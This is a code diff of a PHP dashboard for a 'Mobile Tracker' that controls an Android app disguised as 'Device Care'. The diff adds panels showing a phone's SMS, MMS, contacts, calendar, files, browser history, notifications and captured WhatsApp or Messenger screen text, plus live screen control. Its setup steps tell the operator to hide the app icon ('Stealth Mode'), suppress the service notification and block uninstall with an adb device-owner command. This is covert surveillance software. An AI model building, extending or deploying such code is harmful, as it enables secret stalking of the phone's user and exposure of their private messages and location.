@@ -28,14 +28,14 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     try {
         if ($action === 'regenerate_key') {
             $newKey = tracker_generate_enroll_key($conn);
-            $_SESSION['tracker_flash'] = ['type' => 'success', 'msg' => 'New enrollment key generated: ' . $newKey . ' — click Generate APK to rebuild the APK with this key.'];
+            $_SESSION['tracker_flash'] = ['type' => 'success', 'msg' => 'New enrollment key generated: ' . $newKey . ' — rebuild the APK locally with this key and upload it.'];
         } elseif ($action === 'save_enroll_key') {
             $key = trim((string) ($_POST['enroll_key'] ?? ''));
             if (! preg_match('/^[A-Za-z0-9\-_]{8,64}$/', $key)) {
                 $_SESSION['tracker_flash'] = ['type' => 'error', 'msg' => 'Enrollment key must be 8-64 characters (letters, numbers, - or _).'];
             } else {
                 tracker_save_setting($conn, 'tracker_enroll_key', $key);
-                $_SESSION['tracker_flash'] = ['type' => 'success', 'msg' => 'Enrollment key saved. Click Generate APK to rebuild the APK with the new key.'];
+                $_SESSION['tracker_flash'] = ['type' => 'success', 'msg' => 'Enrollment key saved. Rebuild the APK locally with the new key and upload it.'];
             }
         } elseif ($action === 'update_device' && $deviceId > 0) {
             $name   = mb_substr(trim((string) ($_POST['name'] ?? '')), 0, 120);
@@ -206,7 +206,7 @@ if (! function_exists('trk_render_sms_rows')) {
     {
         $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
         if (! $items) {
-            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No messages loaded yet. Click <strong>Read Messages</strong> in the command sidebar.</td></tr>';
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync messages...</td></tr>';
         }
         $html = '';
         foreach ($items as $it) {
@@ -227,7 +227,7 @@ if (! function_exists('trk_render_call_rows')) {
     {
         $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
         if (! $items) {
-            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">No call log loaded yet. Click <strong>Call Logs</strong> in the command sidebar.</td></tr>';
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync call logs...</td></tr>';
         }
         $html = '';
         foreach ($items as $it) {
@@ -253,7 +253,7 @@ if (! function_exists('trk_render_apps_rows')) {
         $data = is_array($snap['data'] ?? null) ? $snap['data'] : [];
         $apps = is_array($data['apps'] ?? null) ? $data['apps'] : [];
         if (! $apps) {
-            return '<tr><td colspan="5" class="trk-muted" style="text-align:center; padding:1.2rem;">No app list loaded yet. Click <strong>Apps &amp; Usage</strong> in the command sidebar.</td></tr>';
+            return '<tr><td colspan="5" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync apps &amp; usage...</td></tr>';
         }
         $html = '';
         if (empty($data['usage_access'])) {
@@ -266,6 +266,155 @@ if (! function_exists('trk_render_apps_rows')) {
                 . '<td>' . htmlspecialchars(trk_fmt_ms_dur($a['foreground_ms'] ?? 0)) . '</td>'
                 . '<td>' . htmlspecialchars(trk_fmt_ms($a['last_used'] ?? 0)) . '</td>'
                 . '<td>' . ($sys ? '<span class="trk-badge neutral">System</span>' : '<span class="trk-badge online">User</span>') . '</td></tr>';
+        }
+
+        return $html;
+    }
+}
+
+if (! function_exists('trk_render_notif_rows')) {
+    function trk_render_notif_rows(?array $snap): string
+    {
+        $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
+        if (! $items) {
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for notifications from the phone...</td></tr>';
+        }
+        $html = '';
+        foreach ($items as $it) {
+            $html .= '<tr><td><strong style="color:#fff;">' . htmlspecialchars((string) ($it['app'] ?? 'App')) . '</strong></td>'
+                . '<td>' . htmlspecialchars((string) ($it['title'] ?? '')) . '</td>'
+                . '<td style="white-space:normal; word-break:break-word; max-width:420px;">' . htmlspecialchars((string) ($it['text'] ?? '')) . '</td>'
+                . '<td>' . htmlspecialchars(trk_fmt_ms($it['time'] ?? 0)) . '</td></tr>';
+        }
+
+        return $html;
+    }
+}
+
+if (! function_exists('trk_render_chat_screen')) {
+    function trk_render_chat_screen(?array $snap, string $pkg = ''): string
+    {
+        $data = is_array($snap['data'] ?? null) ? $snap['data'] : [];
+        $entry = $data;
+        if ($pkg !== '' && is_array($data['apps'][$pkg] ?? null)) {
+            $entry = $data['apps'][$pkg];
+        }
+        $texts = is_array($entry['texts'] ?? null) ? $entry['texts'] : [];
+        if (! $texts) {
+            return '<div class="trk-empty" style="padding:1.4rem 0.5rem;"><i class="fas fa-comments"></i>Waiting for chat screen text... Open WhatsApp, Messenger or another chat app on the phone.</div>';
+        }
+        $html = '<div class="trk-sub" style="margin-bottom:0.6rem;">' . htmlspecialchars((string) ($entry['app'] ?? 'Chat')) . ' · ' . htmlspecialchars(trk_fmt_ms($entry['time'] ?? 0)) . '</div>'
+            . '<div style="display:flex; flex-direction:column; gap:0.35rem; max-height:420px; overflow-y:auto;">';
+        foreach ($texts as $t) {
+            $html .= '<div class="trk-chat-line">' . htmlspecialchars((string) $t) . '</div>';
+        }
+
+        return $html . '</div>';
+    }
+}
+
+if (! function_exists('trk_render_mms_rows')) {
+    function trk_render_mms_rows(?array $snap): string
+    {
+        $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
+        if (! $items) {
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync MMS...</td></tr>';
+        }
+        $html = '';
+        foreach ($items as $it) {
+            $body = trim((string) ($it['subject'] ?? ''));
+            if ($body !== '') {
+                $body .= ' — ';
+            }
+            $body .= (string) ($it['body'] ?? '');
+            $html .= '<tr><td><strong style="color:#fff;">' . htmlspecialchars((string) ($it['address'] ?? '—')) . '</strong></td>'
+                . '<td style="white-space:normal; word-break:break-word; max-width:420px;">' . htmlspecialchars($body) . '</td>'
+                . '<td><span class="trk-badge neutral">' . htmlspecialchars(ucfirst((string) ($it['type'] ?? 'mms'))) . '</span></td>'
+                . '<td>' . htmlspecialchars(trk_fmt_ms($it['date'] ?? 0)) . '</td></tr>';
+        }
+
+        return $html;
+    }
+}
+
+if (! function_exists('trk_render_contacts_rows')) {
+    function trk_render_contacts_rows(?array $snap): string
+    {
+        $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
+        if (! $items) {
+            return '<tr><td colspan="3" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync contacts...</td></tr>';
+        }
+        $html = '';
+        foreach ($items as $it) {
+            $html .= '<tr><td><strong style="color:#fff;">' . htmlspecialchars((string) ($it['name'] ?? '—')) . '</strong></td>'
+                . '<td>' . htmlspecialchars((string) ($it['number'] ?? '—')) . '</td>'
+                . '<td><span class="trk-badge neutral">' . htmlspecialchars(ucfirst((string) ($it['type'] ?? 'phone'))) . '</span></td></tr>';
+        }
+
+        return $html;
+    }
+}
+
+if (! function_exists('trk_render_calendar_rows')) {
+    function trk_render_calendar_rows(?array $snap): string
+    {
+        $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
+        if (! $items) {
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync calendar events...</td></tr>';
+        }
+        $html = '';
+        foreach ($items as $it) {
+            $html .= '<tr><td><strong style="color:#fff;">' . htmlspecialchars((string) ($it['title'] ?? '—')) . '</strong>'
+                . (! empty($it['description']) ? '<div class="trk-sub">' . htmlspecialchars((string) $it['description']) . '</div>' : '') . '</td>'
+                . '<td>' . htmlspecialchars(! empty($it['all_day']) ? 'All day' : trk_fmt_ms($it['start'] ?? 0)) . '</td>'
+                . '<td>' . htmlspecialchars(! empty($it['all_day']) ? '—' : trk_fmt_ms($it['end'] ?? 0)) . '</td>'
+                . '<td>' . htmlspecialchars((string) ($it['location'] ?? '') ?: '—') . '</td></tr>';
+        }
+
+        return $html;
+    }
+}
+
+if (! function_exists('trk_render_files_rows')) {
+    function trk_render_files_rows(?array $snap): string
+    {
+        $items = is_array($snap['data']['items'] ?? null) ? $snap['data']['items'] : [];
+        if (! $items) {
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for the phone to sync files...</td></tr>';
+        }
+        $html = '';
+        foreach ($items as $it) {
+            $size = (int) ($it['size'] ?? 0);
+            $sizeTxt = $size >= 1048576 ? number_format($size / 1048576, 2) . ' MB' : ($size >= 1024 ? number_format($size / 1024, 1) . ' KB' : $size . ' B');
+            $html .= '<tr><td><strong style="color:#fff;">' . htmlspecialchars((string) ($it['name'] ?? '—')) . '</strong></td>'
+                . '<td class="trk-muted" style="font-family:monospace; font-size:0.74rem; word-break:break-all;">' . htmlspecialchars((string) ($it['path'] ?? '')) . '</td>'
+                . '<td>' . htmlspecialchars($sizeTxt) . '</td>'
+                . '<td>' . htmlspecialchars(trk_fmt_ms($it['date'] ?? 0)) . '</td></tr>';
+        }
+
+        return $html;
+    }
+}
+
+if (! function_exists('trk_render_site_web_rows')) {
+    function trk_render_site_web_rows(?array $snap): string
+    {
+        $data  = is_array($snap['data'] ?? null) ? $snap['data'] : [];
+        $items = is_array($data['items'] ?? null) ? $data['items'] : [];
+        if (! $items && ! empty($data['url'])) {
+            $items = [['url' => $data['url'], 'title' => $data['title'] ?? '', 'app' => $data['app'] ?? '', 'time' => $data['time'] ?? 0]];
+        }
+        if (! $items) {
+            return '<tr><td colspan="4" class="trk-muted" style="text-align:center; padding:1.2rem;">Waiting for browser activity... Open a website in Chrome on the phone.</td></tr>';
+        }
+        $html = '';
+        foreach ($items as $it) {
+            $url = (string) ($it['url'] ?? '');
+            $link = $url !== '' ? '<a href="' . htmlspecialchars($url) . '" target="_blank" rel="noopener" style="color:var(--primary-light); text-decoration:none; word-break:break-all;">' . htmlspecialchars($url) . '</a>' : '—';
+            $html .= '<tr><td>' . $link . '</td>'
+                . '<td>' . htmlspecialchars((string) ($it['title'] ?? '') ?: '—') . '</td>'
+                . '<td>' . htmlspecialchars((string) ($it['app'] ?? '') ?: 'Browser') . '</td>'
+                . '<td>' . htmlspecialchars(trk_fmt_ms($it['time'] ?? 0)) . '</td></tr>';
         }
 
         return $html;
@@ -338,7 +487,15 @@ require_once dirname(__DIR__) . '/includes/header.php';
     .trk-manage-layout { display: grid; grid-template-columns: 230px minmax(0, 1fr); gap: 1.25rem; align-items: start; }
     .trk-cmd-sidebar { position: sticky; top: 1rem; padding: 1rem; }
     .trk-cmd-sidebar h3 { margin-bottom: 0.3rem; }
-    .trk-actions-list { display: flex; flex-direction: column; gap: 0.45rem; }
+    .trk-menu-list { display: flex; flex-direction: column; gap: 0.5rem; }
+    .trk-menu-group { border: 1px solid var(--border-color); border-radius: 10px; background: rgba(148, 163, 184, 0.03); overflow: hidden; }
+    .trk-menu-group > summary { list-style: none; display: flex; align-items: center; gap: 9px; padding: 9px 11px; cursor: pointer; font-weight: 700; font-size: 0.8rem; color: #fff; user-select: none; }
+    .trk-menu-group > summary::-webkit-details-marker { display: none; }
+    .trk-menu-group > summary > i:first-child { color: var(--primary-light); width: 18px; text-align: center; flex-shrink: 0; }
+    .trk-menu-group > summary:hover { background: rgba(var(--primary-rgb), 0.08); }
+    .trk-menu-chev { margin-left: auto; font-size: 0.7rem; color: var(--text-muted); transition: transform 0.18s ease; }
+    .trk-menu-group[open] .trk-menu-chev { transform: rotate(180deg); }
+    .trk-submenu { display: flex; flex-direction: column; gap: 0.4rem; padding: 0.15rem 0.5rem 0.55rem 0.5rem; }
     .trk-action-btn { display: flex; flex-direction: row; align-items: center; justify-content: flex-start; gap: 10px; padding: 9px 11px; border-radius: 10px; background: var(--bg-input); border: 1px solid var(--border-color); color: #fff; font-weight: 600; font-size: 0.8rem; cursor: pointer; transition: all 0.18s ease; text-align: left; width: 100%; }
     .trk-action-btn i { font-size: 0.95rem; color: var(--primary-light); width: 18px; text-align: center; flex-shrink: 0; }
     .trk-action-btn:hover { border-color: var(--primary); transform: translateX(2px); background: rgba(var(--primary-rgb), 0.08); }
@@ -357,6 +514,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
     .trk-snap-tab:hover { border-color: var(--primary); color: #fff; }
     .trk-snap-tab.active { background: rgba(var(--primary-rgb), 0.16); border-color: var(--primary); color: #fff; }
     .trk-snap-tab .cnt { font-size: 0.7rem; color: var(--text-muted); font-weight: 700; }
+    .trk-chat-line { background: var(--bg-input); border: 1px solid var(--border-color); border-radius: 8px; padding: 7px 10px; font-size: 0.82rem; color: var(--text-secondary); white-space: pre-wrap; word-break: break-word; }
     .trk-map-wrap { position: relative; height: 360px; border-radius: 12px; overflow: hidden; border: 1px solid var(--border-color); background: var(--bg-input); }
     #trackerMap { width: 100%; height: 100%; z-index: 1; }
     .trk-map-empty { position: absolute; inset: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 8px; color: var(--text-muted); font-size: 0.86rem; z-index: 2; background: var(--bg-input); text-align: center; padding: 1rem; }
@@ -383,7 +541,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
         .trk-grid-2 { grid-template-columns: 1fr; }
         .trk-manage-layout { grid-template-columns: 1fr; }
         .trk-cmd-sidebar { position: static; }
-        .trk-actions-list { display: grid; grid-template-columns: repeat(auto-fill, minmax(150px, 1fr)); }
+        .trk-submenu { display: grid; grid-template-columns: repeat(auto-fill, minmax(150px, 1fr)); }
     }
     @media (max-width: 576px) {
         .trk-stats { grid-template-columns: 1fr; }
@@ -401,7 +559,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
         <div>
             <p class="trk-eyebrow">Security // Device Management</p>
             <h1>Mobile Tracker</h1>
-            <p>Track your Android phones, view live location and battery, and send remote commands from one place.</p>
+            <p>Track your Android phones, view live location and battery, and control them live from one place.</p>
         </div>
         <div style="display:flex; gap:8px; flex-wrap:wrap;">
             <button type="button" class="trk-btn" id="trkRefreshList"><i class="fas fa-rotate"></i> Refresh</button>
@@ -432,7 +590,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
         </div>
         <div class="trk-stat">
             <div class="trk-stat-icon amber"><i class="fas fa-hourglass-half"></i></div>
-            <div><div class="trk-stat-val" id="statPending"><?php echo (int) $stats['pending']; ?></div><div class="trk-stat-lbl">Pending Commands</div></div>
+            <div><div class="trk-stat-val" id="statPending"><?php echo (int) $stats['pending']; ?></div><div class="trk-stat-lbl">Pending Actions</div></div>
         </div>
     </div>
 
@@ -540,27 +698,25 @@ require_once dirname(__DIR__) . '/includes/header.php';
                     <a href="<?php echo htmlspecialchars($apkUrl); ?>" class="trk-btn primary sm" download><i class="fas fa-download"></i> Download</a>
                 </div>
             <?php else: ?>
-                <div class="trk-alert" style="margin-bottom:0.9rem; background:var(--bg-input); border:1px solid var(--border-color); color:var(--text-secondary);"><i class="fas fa-circle-info"></i> No APK generated yet. Click <strong>Generate APK</strong> below.</div>
+                <div class="trk-alert" style="margin-bottom:0.9rem; background:var(--bg-input); border:1px solid var(--border-color); color:var(--text-secondary);"><i class="fas fa-circle-info"></i> No APK uploaded yet. Build it locally and upload <code class="trk-code">public/downloads/mobile-tracker.apk</code>.</div>
             <?php endif; ?>
 
             <div style="display:flex; align-items:center; gap:8px; flex-wrap:wrap; margin-bottom:0.65rem;">
-                <button type="button" class="trk-btn primary" id="trkGenerateApk"><i class="fas fa-wand-magic-sparkles"></i> Generate APK</button>
                 <span class="trk-sub">Base URL: <code class="trk-code"><?php echo htmlspecialchars(SITE_URL); ?></code></span>
                 <span class="trk-sub">· Key: <code class="trk-code"><?php echo htmlspecialchars($enrollKey); ?></code></span>
             </div>
-            <p class="trk-muted" style="font-size:0.8rem; margin:0 0 0.9rem 0;">Builds a fresh APK on the server with this site's Base URL and the current enrollment key. When the new APK is ready, the old APK is deleted automatically and replaced.</p>
-
-            <div id="trkBuildStatus" class="trk-alert" style="display:none; margin-bottom:0.9rem;"></div>
-            <pre id="trkBuildLog" style="display:none; background:var(--bg-input); border:1px solid var(--border-color); border-radius:10px; padding:0.75rem 0.9rem; font-size:0.72rem; line-height:1.5; color:var(--text-muted); max-height:220px; overflow:auto; white-space:pre-wrap; word-break:break-word; margin:0 0 0.9rem 0;"></pre>
+            <p class="trk-muted" style="font-size:0.8rem; margin:0 0 0.9rem 0;">APK builds run on your local PC, not on this server. Run <code class="trk-code">build-apk.ps1</code> (or <code class="trk-code">build-apk.bat</code>) in the project root, then upload the generated <code class="trk-code">public/downloads/mobile-tracker.apk</code> to the server.</p>
 
             <ol class="trk-guide">
                 <li>Install the APK on your Android phone (allow "Install unknown apps").</li>
                 <li>Open <strong>Device Care</strong> from the app drawer (or dial <code class="trk-code">*#*#4726#*#*</code>). Permissions are requested automatically on first open.</li>
-                <li>Tap <strong>Grant All Permissions</strong> (allow Location "all the time", SMS, Call Log, Contacts, Photos) and <strong>Enable Device Admin</strong>.</li>
-                <li>For Live Screen &amp; remote control, tap <strong>Enable Accessibility (Live Control)</strong> and <strong>Usage Access (App Activity)</strong> in the app.</li>
+                <li>Tap <strong>Grant All Permissions</strong> (allow Location "all the time", SMS, Call Log, Contacts, Calendar, Photos) and <strong>Enable Device Admin</strong>.</li>
+                <li>For Live Screen, remote control, chat screen &amp; browser capture, tap <strong>Enable Accessibility (Live Control)</strong> and <strong>Usage Access (App Activity)</strong> in the app.</li>
+                <li>For WhatsApp / Messenger / other chat notifications, tap <strong>Enable Notification Access (Chats)</strong> in the app.</li>
+                <li>To hide the service notification, tap <strong>Hide Service Notification (Settings)</strong> in the app and turn the Device Care channel off.</li>
                 <li>Tap <strong>Hide Launcher Icon (Stealth Mode)</strong> to remove the icon. Reopen later by dialing <code class="trk-code">*#*#4726#*#*</code>.</li>
                 <li>For uninstall protection, connect USB with ADB and run:<br><code class="trk-code">adb shell dpm set-device-owner com.nurlab.devicecare/.TrackerAdminReceiver</code></li>
-                <li>The phone auto-registers and appears in the list above within seconds.</li>
+                <li>The phone auto-registers and appears in the list above within seconds. While the Manage page is open, live screen, messages, call logs, apps, gallery, contacts, calendar, files, notifications and chat screen sync automatically.</li>
             </ol>
         </div>
     </div>
@@ -671,131 +827,6 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 doDel();
             }
         });
-
-        // ---- Server-side APK generator ----
-        var SITE_URL = <?php echo json_encode(SITE_URL); ?>;
-        var buildBtn = document.getElementById('trkGenerateApk');
-        var buildStatusEl = document.getElementById('trkBuildStatus');
-        var buildLogEl = document.getElementById('trkBuildLog');
-        var buildTimer = null;
-        var buildWasRunning = false;
-
-        function showBuildStatus(state, msg, logTail) {
-            if (!buildStatusEl) return;
-            buildStatusEl.style.display = 'flex';
-            if (state === 'running') {
-                buildStatusEl.className = 'trk-alert';
-                buildStatusEl.style.background = 'rgba(var(--primary-rgb), 0.1)';
-                buildStatusEl.style.border = '1px solid rgba(var(--primary-rgb), 0.25)';
-                buildStatusEl.style.color = 'var(--primary-light)';
-                buildStatusEl.innerHTML = '<i class="fas fa-spinner fa-spin"></i> <span>' + esc(msg || 'Building APK...') + '</span>';
-            } else if (state === 'success') {
-                buildStatusEl.className = 'trk-alert success';
-                buildStatusEl.style.background = '';
-                buildStatusEl.style.border = '';
-                buildStatusEl.style.color = '';
-                buildStatusEl.innerHTML = '<i class="fas fa-circle-check"></i> <span>' + esc(msg || 'APK generated successfully.') + '</span>';
-            } else {
-                buildStatusEl.className = 'trk-alert error';
-                buildStatusEl.style.background = '';
-                buildStatusEl.style.border = '';
-                buildStatusEl.style.color = '';
-                buildStatusEl.innerHTML = '<i class="fas fa-circle-exclamation"></i> <span>' + esc(msg || 'APK build failed.') + '</span>';
-            }
-            if (buildLogEl) {
-                if (state === 'error' && logTail) {
-                    buildLogEl.style.display = 'block';
-                    buildLogEl.textContent = logTail;
-                } else {
-                    buildLogEl.style.display = 'none';
-                    buildLogEl.textContent = '';
-                }
-            }
-        }
-
-        function stopBuildPolling() {
-            if (buildTimer) {
-                clearInterval(buildTimer);
-                buildTimer = null;
-            }
-        }
-
-        function pollBuild() {
-            fetch(ADMIN_URL + '/tracker/build-status', { headers: { 'Accept': 'application/json' }, credentials: 'same-origin' })
-                .then(function (r) { return r.json(); })
-                .then(function (d) {
-                    if (!d || !d.success || !d.build) return;
-                    var st = d.build;
-                    if (st.state === 'running') {
-                        buildWasRunning = true;
-                        if (buildBtn) buildBtn.disabled = true;
-                        showBuildStatus('running', st.message || 'Building APK on the server...');
-                        if (!buildTimer) buildTimer = setInterval(pollBuild, 3000);
-                    } else if (st.state === 'success') {
-                        if (buildBtn) buildBtn.disabled = false;
-                        stopBuildPolling();
-                        showBuildStatus('success', st.message || 'APK generated successfully.');
-                        if (buildWasRunning) {
-                            buildWasRunning = false;
-                            toast('New APK generated. Reloading...', true);
-                            setTimeout(function () { window.location.reload(); }, 1500);
-                        }
-                    } else if (st.state === 'error') {
-                        if (buildBtn) buildBtn.disabled = false;
-                        stopBuildPolling();
-                        showBuildStatus('error', st.message || 'APK build failed.', st.log_tail || '');
-                        if (buildWasRunning) {
-                            buildWasRunning = false;
-                            toast('APK build failed.', false);
-                        }
-                    } else {
-                        if (buildBtn) buildBtn.disabled = false;
-                        stopBuildPolling();
-                    }
-                })
-                .catch(function () {});
-        }
-
-        if (buildBtn) buildBtn.addEventListener('click', function () {
-            function doStart() {
-                buildBtn.disabled = true;
-                showBuildStatus('running', 'Starting APK build...');
-                fetch(ADMIN_URL + '/tracker/generate-apk', {
-                    method: 'POST',
-                    credentials: 'same-origin',
-                    headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
-                    body: '{}'
-                })
-                .then(function (r) { return r.json().then(function (j) { return { ok: r.ok, j: j }; }); })
-                .then(function (res) {
-                    if (res.j && res.j.success) {
-                        toast(res.j.message || 'APK build started.', true);
-                        buildWasRunning = true;
-                        if (!buildTimer) buildTimer = setInterval(pollBuild, 3000);
-                        pollBuild();
-                    } else {
-                        buildBtn.disabled = false;
-                        var msg = (res.j && res.j.message) || 'Could not start APK build.';
-                        showBuildStatus('error', msg);
-                        toast(msg, false);
-                    }
-                })
-                .catch(function () {
-                    buildBtn.disabled = false;
-                    showBuildStatus('error', 'Network error while starting APK build.');
-                    toast('Network error while starting APK build.', false);
-                });
-            }
-
-            var confirmMsg = 'Generate a new APK for ' + SITE_URL + ' with the current enrollment key? The existing APK will be replaced automatically.';
-            if (window.NurDialog && window.NurDialog.confirm) {
-                window.NurDialog.confirm(confirmMsg, { title: 'Generate APK' }).then(function (ok) { if (ok) doStart(); });
-            } else if (confirm(confirmMsg)) {
-                doStart();
-            }
-        });
-
-        pollBuild();
         setInterval(refresh, 10000);
     })();
     </script>
@@ -827,42 +858,61 @@ require_once dirname(__DIR__) . '/includes/header.php';
     <?php endif; ?>
 
     <div class="trk-manage-layout">
-        <!-- Left sidebar: Remote Commands -->
+        <!-- Left sidebar: Live Controls (grouped menus + sub-menus) -->
         <aside class="trk-card trk-cmd-sidebar">
-            <h3><i class="fas fa-satellite-dish"></i> Remote Commands</h3>
-            <p class="trk-sub" style="margin:0 0 0.75rem 0;">Runs on the phone within ~10 seconds</p>
-            <div class="trk-actions-list">
-                <?php foreach ($catalog as $cmd => $meta): if (! empty($meta['hidden'])) { continue; } ?>
-                    <button type="button" class="trk-action-btn <?php echo $meta['danger'] ? 'danger' : ''; ?>" data-command="<?php echo htmlspecialchars($cmd); ?>" data-label="<?php echo htmlspecialchars($meta['label']); ?>" data-confirm="<?php echo htmlspecialchars($meta['confirm']); ?>">
-                        <i class="fas <?php echo htmlspecialchars($meta['icon']); ?>"></i>
-                        <span><?php echo htmlspecialchars($meta['label']); ?></span>
-                    </button>
-                <?php endforeach; ?>
+            <h3><i class="fas fa-satellite-dish"></i> Live Controls</h3>
+            <p class="trk-sub" style="margin:0 0 0.75rem 0;">Actions run on the phone instantly</p>
+            <div class="trk-menu-list">
+                <?php $menuGroups = tracker_command_groups(); $firstGroup = true; ?>
+                <?php foreach ($menuGroups as $groupKey => $group): ?>
+                    <details class="trk-menu-group" <?php echo $firstGroup ? 'open' : ''; ?>>
+                        <summary>
+                            <i class="fas <?php echo htmlspecialchars($group['icon']); ?>"></i>
+                            <span><?php echo htmlspecialchars($group['label']); ?></span>
+                            <i class="fas fa-chevron-down trk-menu-chev"></i>
+                        </summary>
+                        <div class="trk-submenu">
+                            <?php foreach ($group['items'] as $item): ?>
+                                <?php if (isset($item['command'])): ?>
+                                    <button type="button" class="trk-action-btn <?php echo ! empty($item['danger']) ? 'danger' : ''; ?>" data-command="<?php echo htmlspecialchars($item['command']); ?>" data-label="<?php echo htmlspecialchars($item['label']); ?>" data-confirm="<?php echo htmlspecialchars($item['confirm'] ?? ''); ?>">
+                                        <i class="<?php echo htmlspecialchars($item['icon']); ?>"></i>
+                                        <span><?php echo htmlspecialchars($item['label']); ?></span>
+                                    </button>
+                                <?php else: ?>
+                                    <button type="button" class="trk-action-btn" data-menu-action="<?php echo htmlspecialchars($item['action']); ?>" data-target="<?php echo htmlspecialchars($item['target']); ?>" data-label="<?php echo htmlspecialchars($item['label']); ?>">
+                                        <i class="<?php echo htmlspecialchars($item['icon']); ?>"></i>
+                                        <span><?php echo htmlspecialchars($item['label']); ?></span>
+                                    </button>
+                                <?php endif; ?>
+                            <?php endforeach; ?>
+                        </div>
+                    </details>
+                <?php $firstGroup = false; endforeach; ?>
             </div>
         </aside>
 
         <div class="trk-manage-main">
             <!-- Live Screen -->
-            <div class="trk-card">
-                <h3><i class="fas fa-tower-broadcast"></i> Live Screen <span class="trk-badge offline" id="trkLiveState" style="margin-left:auto;">No frames yet</span></h3>
+            <div class="trk-card" id="trkLiveCard">
+                <h3><i class="fas fa-tower-broadcast"></i> Live Screen <span class="trk-badge <?php echo $liveMedia ? 'online' : 'offline'; ?>" id="trkLiveState" style="margin-left:auto;"><?php echo $liveMedia ? 'Live' : 'Waiting'; ?></span></h3>
                 <div class="trk-live-wrap">
                     <img id="trkLiveImg" alt="Live screen" style="<?php echo $liveMedia ? '' : 'display:none;'; ?>" src="<?php echo $liveMedia ? htmlspecialchars(tracker_media_url($liveMedia['file_path'])) : ''; ?>">
                     <div class="trk-live-empty" id="trkLiveEmpty" style="<?php echo $liveMedia ? 'display:none;' : ''; ?>">
                         <i class="fas fa-tower-broadcast"></i>
-                        <span>No live screen yet. Click <strong>Start Live Screen</strong> in the sidebar.<br>Live view needs <strong>Accessibility</strong> enabled on the phone (Device Care app → Enable Accessibility).</span>
+                        <span>Waiting for live screen… Live view starts automatically while this page is open.<br>Make sure <strong>Accessibility (Live Control)</strong> is enabled in Device Care on the phone.</span>
                     </div>
                 </div>
                 <div class="trk-live-controls">
                     <button type="button" class="trk-btn sm" data-live-nav="back"><i class="fas fa-arrow-left"></i> Back</button>
                     <button type="button" class="trk-btn sm" data-live-nav="home"><i class="fas fa-house"></i> Home</button>
                     <button type="button" class="trk-btn sm" data-live-nav="recents"><i class="fas fa-layer-group"></i> Recents</button>
-                    <span class="trk-sub" id="trkLiveHint">Click on the screen image to send a tap.</span>
+                    <span class="trk-sub" id="trkLiveHint">Streams automatically while this page is open. Click the screen image to tap.</span>
                 </div>
             </div>
 
             <div class="trk-grid-2">
         <!-- Map -->
-        <div class="trk-card">
+        <div class="trk-card" id="trkMapCard">
             <h3><i class="fas fa-map-location-dot"></i> Live Location
                 <a href="#" target="_blank" rel="noopener" id="devMapLink" class="trk-btn sm" style="margin-left:auto; display:none;"><i class="fas fa-up-right-from-square"></i> Google Maps</a>
             </h3>
@@ -870,7 +920,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 <div id="trackerMap"></div>
                 <div class="trk-map-empty" id="trackerMapEmpty" style="<?php echo ($devicePub['last_lat'] !== null && $devicePub['last_lng'] !== null) ? 'display:none;' : ''; ?>">
                     <i class="fas fa-location-crosshairs"></i>
-                    <span>No location received yet.<br>Tap <strong>Locate Now</strong> to request the phone's GPS.</span>
+                    <span>No location received yet.<br>Location updates automatically; tap <strong>Locate Now</strong> in Live Controls for an instant fix.</span>
                 </div>
             </div>
             <div style="display:flex; justify-content:space-between; gap:10px; flex-wrap:wrap; margin-top:0.75rem; font-size:0.8rem; color:var(--text-muted);">
@@ -930,11 +980,11 @@ require_once dirname(__DIR__) . '/includes/header.php';
     </div>
 
     <!-- Media gallery -->
-    <div class="trk-card">
+    <div class="trk-card" id="trkMediaCard">
         <h3><i class="fas fa-images"></i> Media Gallery <span class="trk-sub" style="font-weight:500; margin-left:4px;" id="mediaCount">(<?php echo count($mediaList); ?>)</span></h3>
         <div class="trk-media-grid" id="trkMediaGrid">
             <?php if (! $mediaList): ?>
-                <div class="trk-empty" style="grid-column:1/-1; padding:1.4rem 0.5rem;"><i class="fas fa-camera"></i>No photos, gallery images or screenshots yet. Use the camera, screenshot or Fetch Gallery commands.</div>
+                <div class="trk-empty" style="grid-column:1/-1; padding:1.4rem 0.5rem;"><i class="fas fa-camera"></i>No photos, gallery images or screenshots yet. Gallery syncs automatically; use Camera or Screenshot in Live Controls.</div>
             <?php else: ?>
                 <?php foreach ($mediaList as $m): ?>
                     <div class="trk-media-item" data-media-id="<?php echo (int) $m['id']; ?>">
@@ -951,19 +1001,38 @@ require_once dirname(__DIR__) . '/includes/header.php';
         </div>
     </div>
 
-    <!-- Phone data snapshots: Messages / Call Logs / Apps -->
+    <!-- Phone data snapshots -->
     <div class="trk-card">
-        <h3><i class="fas fa-database"></i> Phone Data <span class="trk-sub" style="font-weight:500; margin-left:4px;">Messages, call logs &amp; app usage</span></h3>
+        <h3><i class="fas fa-database"></i> Phone Data <span class="trk-sub" style="font-weight:500; margin-left:4px;">Synced live from the phone</span></h3>
         <div class="trk-snap-tabs">
